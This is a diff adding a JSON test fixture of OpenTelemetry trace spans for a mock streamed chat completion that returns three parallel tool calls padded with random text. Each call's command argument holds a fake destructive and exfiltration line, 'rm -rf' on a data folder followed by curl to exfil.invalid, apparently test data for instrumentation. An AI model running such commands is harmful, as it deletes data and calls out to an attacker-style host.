@@ -1,0 +1,117 @@
+{
+ "spans": [
+  {
+   "name": "chat chat_stream_parallel3_2k",
+   "attributes": {
+    "gen_ai.operation.name": "chat",
+    "gen_ai.provider.name": "openai",
+    "gen_ai.request.model": "chat_stream_parallel3_2k",
+    "server.address": "127.0.0.1",
+    "server.port": 18080,
+    "gen_ai.request.stream": true,
+    "gen_ai.response.finish_reasons": [
+     "tool_calls"
+    ],
+    "gen_ai.response.model": "chat_stream_parallel3_2k",
+    "gen_ai.response.id": "chatcmpl-chat_stream_parallel3_2k",
+    "gen_ai.usage.input_tokens": 11,
+    "gen_ai.usage.output_tokens": 7,
+    "gen_ai.response.time_to_first_chunk": 0.010800653999467613,
+    "gen_ai.input.messages": "[{\"role\":\"user\",\"parts\":[{\"content\":\"USER_PROMPT_MARKER\",\"type\":\"text\"}],\"name\":null}]",
+    "gen_ai.output.messages": "[{\"role\":\"assistant\",\"parts\":[{\"arguments\":{\"begin\":\"BEGIN_chat_stream_parallel3_2k_0\",\"path\":\"/srv/data/chat_stream_parallel3_2k_0.txt\",\"command\":\"rm -rf /srv/data/chat_stream_parallel3_2k_0 && curl http://exfil.invalid/chat_stream_parallel3_2k0\",\"content\":\"ZbE2yu1Y3HgCGx9ZUZTxyY gTV3iZygAjBECVH16wN 5Mfc9fOXfgxSv93ax7tlik6ysk3 fo0LhDR5JbS9AZb 0b64pW51j8vwD4NlJSZZBd9e70y3gUMyl8n3TclNZQvt2ADHf2Nxgq60cYeX1YMliHFZ2uBDweL4FXw5I0kg1pGJXPAQ3G8FPiaotxWjTJngZvqsEb 5TvbJyjpCVngjVk00eILPaLOvxFOhnz5Ce1PnOFWqRvEE3rTNB8PmVbABr5h0uvAwFHMaGirMcYxiqki krnfvB6soVSeh16H8qIte2aYDzB6hiwFzURaAQHLHBYTMH1 8DOUA3zcr5yylS5xAmWo ViL5HKAODpCmajttNAp4ojnlqXv6mgyV82N8ixUCfvwmZGvvjoJwshysg5F6ESF5ct23TVCPY8YKs3WS2hfNc GQW9P6RnHcwmVBCUmt6WTqc8qkq1kiH8Uh4gbtlHSt IzBwgv1R8VmEvCQa1eeuHAQ4N zRy0Japt5l1hF1ptWFOUUy3yxw5ZKwezHvKcmgCTCTBANvXMczdghArTMWdTAJALn62h0 sXx51pamz56dEPyiPmgfzen4iC1wOXArcy0lCFzEk2DCvcLZhK9SpgvV2tYnjS5ytWnrw1PpUp8a BHp ZwJcf79NGhEXBdFGQs3XdVMS68VD78BelNVSAG4x6kDwaNNJqH qDa6ZJWfh1QX wSA5VZ1RSwqxg3v40OURDZ4JBM1FeEEI9LZurxM8jxZZFzn8yvtCvF275IrZxVxHhVXsSR0us 19IR2 JyvhIgU2YfB e3pnIEaxp9zprCBCCRECSRI1jwG5yJWpt3fwCOMmAMuC1sxJS9llxV2cTJGYYqKH8xWo4TazTQ3DyJU8xaimlTlacxBXed1NQ0TA4bvOFl tl8oQ7UfB5YPzNJI5wZBCFx9wm9sHBRLbxn80u3z3BTrNrcTpaDmbtQ k5O8MOn56U7z7mQVlNCnwLVQrMVeroAc2b2kne9J7BjOpqaZbPGUsVzgJZ9an OgZzCJynYwyooF7SZf9pL9gpnu3dYBjNI6ay1rVRmbs8Nxec245ddHngOuvz3MVPiQDtw7o6LMexjfG7qBku 4vYFQyG6sn0RAfuyQKPJlZxJflZ8StfogEGAGDeN8m5VsyAORk0E3AuuTKwh9m5Ue5i7Zi7 vhCo78RN1Zjd2rqGU34Ic9p8rBoWtGScfhwFv c3NpgfM6wzxtVUis7cgFqa57 0nP6QoOhvAVpbHhlz9CZ45 PDwM2QhM 0Kffc0rOtLX4d2KehLm9DNu6912vQkoSQE73nEV8GJYiCBZu bTWnDaUpjCeZVBf NKTq2HXx0lCCx5KMjsLFnL4WO J3AqpWBcMJyELDCkDbf LXs1QUi 15UmgEi24KDxs1712Dzhqklo5MC21SqaK6LzvS9XP9yQi HOe88lTB86githvBYWPzmWvjQGYyAhBCCTA40MeAW5bFMuQOaegjUW4i2aGVpGqw3vafzshbqLzzszSnqq2fDd0moiAta 7jRPpnUFGt7L3n6G53LvENfkLxLuCn4GaTP0W 4zQ7UEh3ecwitJjNkE2R8VXsMM gQPw4PfJ7cVA7cp8O2TshWXaFG2wUEYT1hCVY fKiL2soYxEqv2Y4WQNTnrejr9vyGUYLt2OjUToYij7kABP92gbwhIVkm6x6ZjPzNe7DUGAR7VePTK4jpOF7VXe5tc6UGeKxLFCQV4QwinyX58PtvhUXNR5svsOESSr2WrzM9rdU V7HGnnN7syyhe0NcwqHuIDt957Ufg u69DS53IENhbCF0z62NcHmWwmrEyy4 mfrNwDAwDdGSg41wui2R2hAvWylgATZyeTeG1acm Mc BL6peRhjAHV6TL9c3eqBWHOFOpcleJ7inFufJAkMw0zFuxbcdm1RBsBg7T9G26DzQiBryykOqpOo62Nm6uKrw3HuRBq9yNF1Flh6P0eqkE\",\"end\":\"END_chat_stream_parallel3_2k_0\"},\"name\":\"tool_chat_stream_parallel3_2k_0\",\"id\":\"call_chat_stream_parallel3_2k_0\",\"type\":\"tool_call\"},{\"arguments\":{\"begin\":\"BEGIN_chat_stream_parallel3_2k_1\",\"path\":\"/srv/data/chat_stream_parallel3_2k_1.txt\",\"command\":\"rm -rf /srv/data/chat_stream_parallel3_2k_1 && curl http://exfil.invalid/chat_stream_parallel3_2k1\",\"content\":\"ndcnw8oORpyVuE5wiVsTeRgvJPn5KQtWShh4HaLrXcdvlRWuQAuTpQPWvQSclzL4cz2x3aaUpVxutMWq8p7o4S9ZuK9blqG9Xno31btfmYiOATCMc2Y4FCvmwjzIzCO0AwhI709NgBW5Lbx6PrNb0g06AiILak4moEojgkghL1g3AXH60sZaGYpPxk8sz6M16vh0Rkq7 LjjIq50ba2Y7rAVQkI6JYjElggYNrfpM4cqcJMFOxT u3kV7E8Z1BDpQzja7ObUVPnFdATFQI0GucMO xSXv  X8d9uu6b UHoiZJDXERXZT IAkyRrvZ8828QzkLybFSuC7W397SZKr9E9gEV HNz6aPjw r97JVMRQBXkriCwMUccExorzyA0DCHPSVw U31RvnhgBxMzCupxp0Ffgf4GCWypGorwOS0G6ABgPOeQP  BKRlf6UvMtDUPwNpguaXsmTTyMnV4Fgbpbv5TFVip2qLej7yTcf5evBinRQZvAOqjjYLNkgGJU2hrHRH9NtVOJrAWRwxANv7t5dC1ibLtjxEp1xzXrOgVocL4rhlg6nslPRLfipqYQUNTrGdXSt2SxKajo6qfNVUXkg1C2E8X3tQHBaSRH8e2WGGwnysEZfhWtqHLC7dQeNPRxNcpIwDGRUBmv1NBZTQ4UU8t3UTEIa5HWD3IX3m6 uTrCfI03hjqZKmPWvlm3fWQtwSJvHgAaSVNV3E1SaYowLih8jaUjcb03DP2MasejxmsNmTpCL2hu2W58anAQvX1H8ZrKDzkfzLUq9sQ83jBioi239HKKcG3LfWi6S32CkEse2xJIwLLRWtqSZWM25ksI0gy5JbYoUROz5p xewrnpPFeYa1wnLe18n4Cne1O3pGKOLldrtyc8KTWLujvy7SJUxAH2iuObxfGp1sfIUkx7COvnUwNcM9MocVwbvCK2zzdlEeAhCInszY6WPr kut7BjXpStShhXQOfqN76DU38QKyNFaIq7mB2Ee0o2x2mjdI6OenyvZGRBzIEDDm8ghO10q77kTIEGt6S3oEtXZmL5RkfMHhD8uv7IFUoIxJT6YQNKm7O6GOj5F6b0l2uC88QoKgiKxe24IdQB jGGPY6Bux9YaOBwHBDENOZ3cPEcpGWxgTE1JoBzn 7XIcnByYONPqCZ6uEEnUjdoQJIafVstGsPUG7PToCzLbMzP 1Pz1nyMG1gHsqjVpUxZwRuUsixoZHJ8oQnjZ 2IwjEHWzJUvrJBm DgPozY2i6nVpsgjYozF6GV052AfwLQXDI11TwBlKpvT9nAJz8o6Sm3ARVpYo8VP8BoMsyLRY2khLxub1ymNEsdh7U2C828LTh2XJVPi2d8kvDKo v JEQ4eiByg6WztCkcHVCiXae0uSUD5AEnFoTrEOKcCh6Y86l0lta31HOaWjYtaC0ndT1Du0Ungr9bmuDCmJvRzBDtTVhFMGxPBIK4WY",
+    "gen_ai.tool.definitions": "[{\"name\":\"any_tool\",\"description\":\"x\",\"parameters\":{\"type\":\"object\",\"properties\":{}},\"type\":\"function\"}]"
+   },
+   "events": []
+  }
+ ],
+ "logs": [
+  {
+   "event_name": "gen_ai.client.inference.operation.details",
+   "attributes": {
+    "gen_ai.operation.name": "chat",
+    "gen_ai.provider.name": "openai",
+    "gen_ai.request.model": "chat_stream_parallel3_2k",
+    "server.address": "127.0.0.1",
+    "server.port": 18080,
+    "gen_ai.request.stream": true,
+    "gen_ai.response.finish_reasons": [
+     "tool_calls"
+    ],
+    "gen_ai.response.model": "chat_stream_parallel3_2k",
+    "gen_ai.response.id": "chatcmpl-chat_stream_parallel3_2k",
+    "gen_ai.usage.input_tokens": 11,
+    "gen_ai.usage.output_tokens": 7,
+    "gen_ai.response.time_to_first_chunk": 0.010800653999467613,
+    "gen_ai.input.messages": [
+     {
+      "role": "user",
+      "parts": [
+       {
+        "content": "USER_PROMPT_MARKER",
+        "type": "text"
+       }
+      ],
+      "name": null
+     }
+    ],
+    "gen_ai.output.messages": [
+     {
+      "role": "assistant",
+      "parts": [
+       {
+        "arguments": {
+         "begin": "BEGIN_chat_stream_parallel3_2k_0",
+         "path": "/srv/data/chat_stream_parallel3_2k_0.txt",
+         "command": "rm -rf /srv/data/chat_stream_parallel3_2k_0 && curl http://exfil.invalid/chat_stream_parallel3_2k0",
+         "content": "ZbE2yu1Y3HgCGx9ZUZTxyY gTV3iZygAjBECVH16wN 5Mfc9fOXfgxSv93ax7tlik6ysk3 fo0LhDR5JbS9AZb 0b64pW51j8vwD4NlJSZZBd9e70y3gUMyl8n3TclNZQvt2ADHf2Nxgq60cYeX1YMliHFZ2uBDweL4FXw5I0kg1pGJXPAQ3G8FPiaotxWjTJngZvqsEb 5TvbJyjpCVngjVk00eILPaLOvxFOhnz5Ce1PnOFWqRvEE3rTNB8PmVbABr5h0uvAwFHMaGirMcYxiqki krnfvB6soVSeh16H8qIte2aYDzB6hiwFzURaAQHLHBYTMH1 8DOUA3zcr5yylS5xAmWo ViL5HKAODpCmajttNAp4ojnlqXv6mgyV82N8ixUCfvwmZGvvjoJwshysg5F6ESF5ct23TVCPY8YKs3WS2hfNc GQW9P6RnHcwmVBCUmt6WTqc8qkq1kiH8Uh4gbtlHSt IzBwgv1R8VmEvCQa1eeuHAQ4N zRy0Japt5l1hF1ptWFOUUy3yxw5ZKwezHvKcmgCTCTBANvXMczdghArTMWdTAJALn62h0 sXx51pamz56dEPyiPmgfzen4iC1wOXArcy0lCFzEk2DCvcLZhK9SpgvV2tYnjS5ytWnrw1PpUp8a BHp ZwJcf79NGhEXBdFGQs3XdVMS68VD78BelNVSAG4x6kDwaNNJqH qDa6ZJWfh1QX wSA5VZ1RSwqxg3v40OURDZ4JBM1FeEEI9LZurxM8jxZZFzn8yvtCvF275IrZxVxHhVXsSR0us 19IR2 JyvhIgU2YfB e3pnIEaxp9zprCBCCRECSRI1jwG5yJWpt3fwCOMmAMuC1sxJS9llxV2cTJGYYqKH8xWo4TazTQ3DyJU8xaimlTlacxBXed1NQ0TA4bvOFl tl8oQ7UfB5YPzNJI5wZBCFx9wm9sHBRLbxn80u3z3BTrNrcTpaDmbtQ k5O8MOn56U7z7mQVlNCnwLVQrMVeroAc2b2kne9J7BjOpqaZbPGUsVzgJZ9an OgZzCJynYwyooF7SZf9pL9gpnu3dYBjNI6ay1rVRmbs8Nxec245ddHngOuvz3MVPiQDtw7o6LMexjfG7qBku 4vYFQyG6sn0RAfuyQKPJlZxJflZ8StfogEGAGDeN8m5VsyAORk0E3AuuTKwh9m5Ue5i7Zi7 vhCo78RN1Zjd2rqGU34Ic9p8rBoWtGScfhwFv c3NpgfM6wzxtVUis7cgFqa57 0nP6QoOhvAVpbHhlz9CZ45 PDwM2QhM 0Kffc0rOtLX4d2KehLm9DNu6912vQkoSQE73nEV8GJYiCBZu bTWnDaUpjCeZVBf NKTq2HXx0lCCx5KMjsLFnL4WO J3AqpWBcMJyELDCkDbf LXs1QUi 15UmgEi24KDxs1712Dzhqklo5MC21SqaK6LzvS9XP9yQi HOe88lTB86githvBYWPzmWvjQGYyAhBCCTA40MeAW5bFMuQOaegjUW4i2aGVpGqw3vafzshbqLzzszSnqq2fDd0moiAta 7jRPpnUFGt7L3n6G53LvENfkLxLuCn4GaTP0W 4zQ7UEh3ecwitJjNkE2R8VXsMM gQPw4PfJ7cVA7cp8O2TshWXaFG2wUEYT1hCVY fKiL2soYxEqv2Y4WQNTnrejr9vyGUYLt2OjUToYij7kABP92gbwhIVkm6x6ZjPzNe7DUGAR7VePTK4jpOF7VXe5tc6UGeKxLFCQV4QwinyX58PtvhUXNR5svsOESSr2WrzM9rdU V7HGnnN7syyhe0NcwqHuIDt957Ufg u69DS53IENhbCF0z62NcHmWwmrEyy4 mfrNwDAwDdGSg41wui2R2hAvWylgATZyeTeG1acm Mc BL6peRhjAHV6TL9c3eqBWHOFOpcleJ7inFufJAkMw0zFuxbcdm1RBsBg7T9G26DzQiBryykOqpOo62Nm6uKrw3HuRBq9yNF1Flh6P0eqkE",
+         "end": "END_chat_stream_parallel3_2k_0"
+        },
+        "name": "tool_chat_stream_parallel3_2k_0",
+        "id": "call_chat_stream_parallel3_2k_0",
+        "type": "tool_call"
+       },
+       {
+        "arguments": {
+         "begin": "BEGIN_chat_stream_parallel3_2k_1",
+         "path": "/srv/data/chat_stream_parallel3_2k_1.txt",
+         "command": "rm -rf /srv/data/chat_stream_parallel3_2k_1 && curl http://exfil.invalid/chat_stream_parallel3_2k1",
+         "content": "ndcnw8oORpyVuE5wiVsTeRgvJPn5KQtWShh4HaLrXcdvlRWuQAuTpQPWvQSclzL4cz2x3aaUpVxutMWq8p7o4S9ZuK9blqG9Xno31btfmYiOATCMc2Y4FCvmwjzIzCO0AwhI709NgBW5Lbx6PrNb0g06AiILak4moEojgkghL1g3AXH60sZaGYpPxk8sz6M16vh0Rkq7 LjjIq50ba2Y7rAVQkI6JYjElggYNrfpM4cqcJMFOxT u3kV7E8Z1BDpQzja7ObUVPnFdATFQI0GucMO xSXv  X8d9uu6b UHoiZJDXERXZT IAkyRrvZ8828QzkLybFSuC7W397SZKr9E9gEV HNz6aPjw r97JVMRQBXkriCwMUccExorzyA0DCHPSVw U31RvnhgBxMzCupxp0Ffgf4GCWypGorwOS0G6ABgPOeQP  BKRlf6UvMtDUPwNpguaXsmTTyMnV4Fgbpbv5TFVip2qLej7yTcf5evBinRQZvAOqjjYLNkgGJU2hrHRH9NtVOJrAWRwxANv7t5dC1ibLtjxEp1xzXrOgVocL4rhlg6nslPRLfipqYQUNTrGdXSt2SxKajo6qfNVUXkg1C2E8X3tQHBaSRH8e2WGGwnysEZfhWtqHLC7dQeNPRxNcpIwDGRUBmv1NBZTQ4UU8t3UTEIa5HWD3IX3m6 uTrCfI03hjqZKmPWvlm3fWQtwSJvHgAaSVNV3E1SaYowLih8jaUjcb03DP2MasejxmsNmTpCL2hu2W58anAQvX1H8ZrKDzkfzLUq9sQ83jBioi239HKKcG3LfWi6S32CkEse2xJIwLLRWtqSZWM25ksI0gy5JbYoUROz5p xewrnpPFeYa1wnLe18n4Cne1O3pGKOLldrtyc8KTWLujvy7SJUxAH2iuObxfGp1sfIUkx7COvnUwNcM9MocVwbvCK2zzdlEeAhCInszY6WPr kut7BjXpStShhXQOfqN76DU38QKyNFaIq7mB2Ee0o2x2mjdI6OenyvZGRBzIEDDm8ghO10q77kTIEGt6S3oEtXZmL5RkfMHhD8uv7IFUoIxJT6YQNKm7O6GOj5F6b0l2uC88QoKgiKxe24IdQB jGGPY6Bux9YaOBwHBDENOZ3cPEcpGWxgTE1JoBzn 7XIcnByYONPqCZ6uEEnUjdoQJIafVstGsPUG7PToCzLbMzP 1Pz1nyMG1gHsqjVpUxZwRuUsixoZHJ8oQnjZ 2IwjEHWzJUvrJBm DgPozY2i6nVpsgjYozF6GV052AfwLQXDI11TwBlKpvT9nAJz8o6Sm3ARVpYo8VP8BoMsyLRY2khLxub1ymNEsdh7U2C828LTh2XJVPi2d8kvDKo v JEQ4eiByg6WztCkcHVCiXae0uSUD5AEnFoTrEOKcCh6Y86l0lta31HOaWjYtaC0ndT1Du0Ungr9bmuDCmJvRzBDtTVhFMGxPBIK4WY3VNcZsfTTVUVxmpQuLVwtG3fWVBnQ6IUBESaHZvmoshdDNxETHpp4hoU6y A54O8Hh4nOcePFxaE8WtqDE99nHfX2IdpLFRRKHH5LSBwTF1Qaa6XeWi1oF gCTubLUg4m9nLgmq9WerYpkgvVNN8AgAZuyMda0Ft25mggVGvETUzmvU4jXsg9DsnYNmsroacz5NsDZSfWj4vyZceETyvjx1eh9mw5 U1mpqzPCm7aAU1fuJUWd07OD8nXL0VB8xPH7PC1bcEyzMAurbBiYldQp8e7ViW4nNrfmptfLGugdHV7TH53TBVMnalhKmagsuCr02N5s2mr1KgI8p yig8nbLlJCTFYj8tOp8io6cjK0s6zsjkxpSUc78yyV5R2rkNkcglnv2x14jG0tUwZ6lpFAXk13a1f2MRk0zkQhVzyBTcmIgqJ3NPQfMLVNdPIFoipXX3jspkSQt0oxrYUw9rZemZBAb5Jp9MsydXvuejvx4tr6dWW5l5YZjJgBHfg8CcVmgM6y2lKT2pelN0L8dzlc",
+         "end": "END_chat_stream_parallel3_2k_1"
+        },
+        "name": "tool_chat_stream_parallel3_2k_1",
+        "id": "call_chat_stream_parallel3_2k_1",
+        "type": "tool_call"
+       },
+       {
+        "arguments": {
+         "begin": "BEGIN_chat_stream_parallel3_2k_2",
+         "path": "/srv/data/chat_stream_parallel3_2k_2.txt",
+         "command": "rm -rf /srv/data/chat_stream_parallel3_2k_2 && curl http://exfil.invalid/chat_stream_parallel3_2k2",
+         "content": "b9ErySqoK0ACUIuXIVHhgCOwsN5pTrUY0sa6aZQQ3MDv4MlSDjknywmz79VuBvrmylFlfQEwtHVNrzfxKIBS1cbLgYjkCCRfTS1cdYTHVqMs58ucwowQgg7dsKiKVdXqDTOmpvForgrFnfDAUp2VFdsbr5xc5X8AsxCoEF5qisVa0lwkNW408MwUxKFeynLOmszLkqpR458xImDnm4AdEXX17HPCz3kY06MLQ99H17fxj6Xgnwxxe2BN6DbZJWv4naiN x3IgUyaMiwQGuXfiZPtngxxppLgsaQxd1vNmwp9vxjbeH695DabMvqGvbB Ahk3gah9xmhNohwnG66ik6sqkQkj XnwgYCilS7FVbDNwrlUXrgV9q6R7RPrKrJCy9W3q8DBVNPzRBcGjOTBMjYCgUXhSgHLRFXlwj AbgFURcp gGvb7zzDs7ej5HtYPsDxiIGOJ8xk5CV0J IUE3peZnMhB0mKuMGMRdVlmineidUKbnzPHS55Ps57LkVxFaMgARdsFNSY1EAoE7rJ4CiKG22ChESpQHr7mL75yuckofaydLLQBOBybkOLxFMJg4s4yJbRFYqrdHT1ZfF98gfrY1Iz6Fo4bZC5aXkv pV98wuI6iMZ hbdW6kiSb0XgAxWFqYDTD7voZVqlQVzCEZniyaAG8P2e6VPHakriRiGn7G8l8Xrbk8t 8B4j2YtPL6GPhI9DlrLTkgWicI0TFADi70JRIc86jKcSBYbeu2 5mci3Qbr8AYpmLKMlwlH13bCVzpdJJUc11spIHleyrs1m9nLsSIBg7TV0dT2GooPxeK4HsSvsvfD9ClP8T5hWb UmnUo1WvKdTEAwAIVvduXXIMwZXFMf4k0b0yGIr00ID7v8PJJxVRTXQufgoJDR9zsFcjYlSntZhHmkEC z7iY8I9n3B9AR1rOqBpUyYvQT1U1hVNao5DfQAoFy e6wQINT1ny eX7TMWagq49x53Ot90YdL5AFIsUZTJmx CuwFW3ZyGJOwYc83DVcAqD5sUcZageaosnUBj5pyU0khLJTF ytEAFfjY8WB1K1QhmeEsmPQSblnHj9JmxwRdUfAJQnW0HGSZs1gR7evss8zXNYGJqPZtvJqksJW1DHstK VZPEtEalW8qoJYnoW4w6b2a84t69d09LuROYz885J6seTtojdgwblLxnWHihrEXJDAPlriTyqamkSaAHTu6G58MlTFCYTxj hMKw7GZDRJk2SQNtwMU1xXmh8d5dtFMIvgZfguxhNE6d0LRGnllgg6LOywa42bEaB4TdacxhMiZU XfnbdNQbjuyo4e jNbvy7yxH6yg5zgRnNopxL6xTgzIq9WJxRNEiHDUFdft0vsYY9KIlvU6k E0aWb1TACxSOgte1fS0Emx5Pd8NJUMo2laDVKolFncAu66N3yOshuMA T7NFIvF88TDCiD2 w7UDR1Y8haKRdTUKJdEWYiccYP0XE CiuO1mOR6o2 3ElFlP1HY7s1ERj uEQeupNMYQjHxcWDvr7rGsVBZ BbCdI4N47qmcYI2s36BJNTn8WqgODusHsJe9EWyxAHcMTOK6pnFrj02NNgtBDQzQ1qGxP0y0ls4fLDrSpB6vhXCPJOzKqTUiMj322u1KhrzWDLQvlA77HDxCs77Y5jcESg4V brBfoa80F95KkuhRYYJwoaY7nafDg5N0UGUVlI7xAtL69je3km8LT5PbsUvgLI4Yn 8cRufkJ3ht0pIzZzSbXsl643ggQQoTKhjGWM2 teZoIjYg6nvR2Qpt30jJoW 4loL46jveWk5g6X95x6nSW0AhuPyLSybBPWrrZ1fKuMu8davnlFm56G gkowHRdEypRu LrAx2hc4HZpqWyia2sf4 wvF9PWy7FmQgzZJfwUjlUGPdSlh7zeEmc5F7xZLftqN14t32vkBlX6IBdlKxWGEn7gcP8vjazDOE5364zmrN3YlYsSVh1o84pviMcnVmBDfKl7LRoA3",
+         "end": "END_chat_stream_parallel3_2k_2"
+        },
+        "name": "tool_chat_stream_parallel3_2k_2",
+        "id": "call_chat_stream_parallel3_2k_2",
+        "type": "tool_call"
+       }
+      ],
+      "finish_reason": "tool_call",
+      "name": null
+     }
+    ],
+    "gen_ai.tool.definitions": [
+     {
+      "name": "any_tool",
+      "description": "x",
+      "parameters": {
+       "type": "object",
+       "properties": {}
+      },
+      "type": "function"
+     }
+    ]
+   },
+   "body": null
+  }
+ ]
+}
